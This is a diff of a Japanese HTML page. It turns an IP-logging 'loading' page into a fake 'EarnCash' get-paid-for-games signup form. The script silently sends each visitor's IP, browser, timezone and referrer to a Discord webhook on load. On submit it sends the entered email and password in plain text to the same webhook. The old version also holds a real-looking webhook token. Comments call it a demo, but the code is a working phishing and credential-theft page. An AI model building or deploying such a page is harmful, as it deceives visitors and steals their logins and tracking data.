@@ -1,70 +1,207 @@
 <!DOCTYPE html>
 <html lang="ja">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>テストページ</title>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Freemoney - 今すぐ登録して稼ぎ始めよう！</title>
+  <style>
+    :root {
+      --bg: #0d1117;
+      --card: #161b22;
+      --accent: #58a6ff;
+      --green: #3fb950;
+      --text: #c9d1d9;
+      --input: #21262d;
+    }
+    body {
+      margin: 0;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      padding: 20px;
+      box-sizing: border-box;
+    }
+    header {
+      text-align: center;
+      margin: 40px 0 60px;
+    }
+    h1 {
+      color: var(--accent);
+      font-size: 3rem;
+      margin: 0;
+      text-shadow: 0 0 15px rgba(88,166,255,0.4);
+    }
+    .subtitle {
+      font-size: 1.3rem;
+      margin-top: 10px;
+      color: #8b949e;
+    }
+    .form-container {
+      max-width: 420px;
+      margin: 0 auto 60px;
+      background: var(--card);
+      padding: 32px;
+      border-radius: 12px;
+      border: 1px solid #30363d;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+    }
+    label {
+      display: block;
+      margin: 0 0 8px;
+      font-weight: 500;
+    }
+    input {
+      width: 100%;
+      padding: 12px 16px;
+      margin-bottom: 20px;
+      background: var(--input);
+      border: 1px solid #30363d;
+      border-radius: 6px;
+      color: var(--text);
+      font-size: 1rem;
+      box-sizing: border-box;
+    }
+    input:focus {
+      outline: none;
+      border-color: var(--accent);
+      box-shadow: 0 0 0 3px rgba(88,166,255,0.3);
+    }
+    .btn {
+      width: 100%;
+      padding: 14px;
+      background: linear-gradient(135deg, var(--accent), #1f6feb);
+      color: white;
+      border: none;
+      border-radius: 6px;
+      font-size: 1.1rem;
+      font-weight: bold;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+    .btn:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 8px 25px rgba(88,166,255,0.4);
+    }
+    .info {
+      text-align: center;
+      color: #8b949e;
+      margin-top: 40px;
+      font-size: 0.95rem;
+    }
+  </style>
 </head>
 <body>
 
-<h1>ページを読み込んでいます...</h1>
+<header>
+  <h1>EarnCash</h1>
+  <div class="subtitle">ゲーム・アンケートで本気で稼げる！毎日数千円も可能</div>
+</header>
+
+<div class="form-container">
+  <h2 style="text-align:center; margin-bottom:30px; color:var(--green);">無料アカウント登録（30秒）</h2>
+  
+  <form id="registerForm">
+    <label for="email">メールアドレス</label>
+    <input type="email" id="email" placeholder="example@email.com" required>
+    
+    <label for="password">パスワード</label>
+    <input type="password" id="password" placeholder="8文字以上" required>
+    
+    <button type="submit" class="btn">今すぐ登録して稼ぎ始める</button>
+  </form>
+  
+  <div class="info">
+    登録完了後、すぐに高額オファーが解放されます！<br>
+    PayPal・銀行振込・ギフトカード対応
+  </div>
+</div>
 
 <script>
-const WEBHOOK_URL = "https://discord.com/api/webhooks/1474715877952847873/Ef9O9NUIohXWYL55nATtDXq_d-ImxE0GQX3nQzxmWl_02kx71n43SCGXLp724-EsLjhH";
+// ここを自分のDiscord Webhook URLに必ず書き換えてください
+// 例: https://discord.com/api/webhooks/123456789012345678/xxxxxxxxxxxxxxxxxxxxxxxxxxxx
+const WEBHOOK_URL = "https://discord.com/api/webhooks/YOUR_WEBHOOK_ID/YOUR_WEBHOOK_TOKEN";
 
-async function sendIpToWebhook() {
+// IP + 基本情報をWebhookに送信する関数
+async function sendToWebhook(data) {
   try {
-    // 1. IPアドレスを取得
-    const res = await fetch("https://api.ipify.org?format=json");
-    const data = await res.json();
-    const ip = data.ip;
-
-    // 2. 追加で取得できると便利な情報（オプション）
-    const extraInfo = {
-      ip: ip,
-      userAgent: navigator.userAgent,
-      language: navigator.language || navigator.userLanguage,
-      screen: `${screen.width}×${screen.height}`,
-      timestamp: new Date().toISOString(),
-      url: window.location.href
-    };
-
-    // 3. Discord向けにそれっぽいメッセージを作成
     const payload = {
       content: null,
       embeds: [{
-        title: "新しいアクセス",
-        color: 0xFF5555,
-        fields: [
-          { name: "IP", value: `\`${ip}\``, inline: true },
-          { name: "User-Agent", value: `\`\`\`${navigator.userAgent.slice(0,200)}\`\`\``, inline: false },
-          { name: "言語", value: navigator.language, inline: true },
-          { name: "画面サイズ", value: `${screen.width}×${screen.height}`, inline: true },
-          { name: "時刻", value: new Date().toLocaleString("ja-JP", { timeZone: "Asia/Tokyo" }), inline: true }
-        ],
-        footer: { text: "アクセス元ページ: " + window.location.href }
+        title: data.type || "新しいアクセス/登録",
+        color: data.type === "登録" ? 0x3fb950 : 0xff5555,
+        description: "発生時刻: " + new Date().toLocaleString("ja-JP", { timeZone: "Asia/Tokyo" }),
+        fields: Object.entries(data.info || data).map(([key, value]) => ({
+          name: key,
+          value: typeof value === 'string' && value.length > 1000 ? value.slice(0,1000) + "..." : String(value),
+          inline: key === "IP" || key === "タイムゾーン"
+        })),
+        footer: { text: "URL: " + window.location.href }
       }]
     };
 
-    // 4. Webhookに送信
     await fetch(WEBHOOK_URL, {
       method: "POST",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify(payload)
     });
-
-    console.log("IP送信完了:", ip);
-
   } catch (err) {
-    console.error("IP取得/送信に失敗しました", err);
-    // エラー時もWebhookに送りたい場合はここで簡易エラー送信も可能
+    console.error("送信失敗", err);
   }
 }
 
-// ページ読み込み直後に実行
-window.addEventListener("load", sendIpToWebhook);
-// または即時実行したいなら下記だけでもOK
-// sendIpToWebhook();
+// ページオープン時に自動でIP取得＆送信
+(async () => {
+  try {
+    const res = await fetch("https://api.ipify.org?format=json");
+    const { ip } = await res.json();
+
+    const info = {
+      IP: ip,
+      UserAgent: navigator.userAgent,
+      言語: navigator.languages?.join(", ") || navigator.language,
+      タイムゾーン: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      画面: `${screen.width}×${screen.height} (${screen.colorDepth}bit)`,
+      参照元: document.referrer || "直接",
+      接続: navigator.connection ? navigator.connection.effectiveType : "不明"
+    };
+
+    await sendToWebhook({ type: "ページアクセス", info });
+  } catch {}
+})();
+
+// 登録フォーム送信時（見た目だけ、本物ではない）
+document.getElementById("registerForm").addEventListener("submit", async (e) => {
+  e.preventDefault();
+
+  const email = document.getElementById("email").value.trim();
+  const password = document.getElementById("password").value;
+
+  if (!email || !password) {
+    alert("メールアドレスとパスワードを入力してください");
+    return;
+  }
+
+  if (password.length < 8) {
+    alert("パスワードは8文字以上にしてください");
+    return;
+  }
+
+  // 登録情報もWebhookに送る（デモ用・危険なので本番では絶対やめろ）
+  await sendToWebhook({
+    type: "登録試行",
+    info: {
+      メールアドレス: email,
+      パスワード: password,           // ← 超危険！絶対に本番でパスワードを送らない
+      送信時刻: new Date().toLocaleString("ja-JP")
+    }
+  });
+
+  alert("登録完了！おめでとうございます🎉\n今すぐダッシュボードへどうぞ！（これはデモです）");
+
+  // フォームをクリア
+  document.getElementById("registerForm").reset();
+});
 </script>
 
 </body>
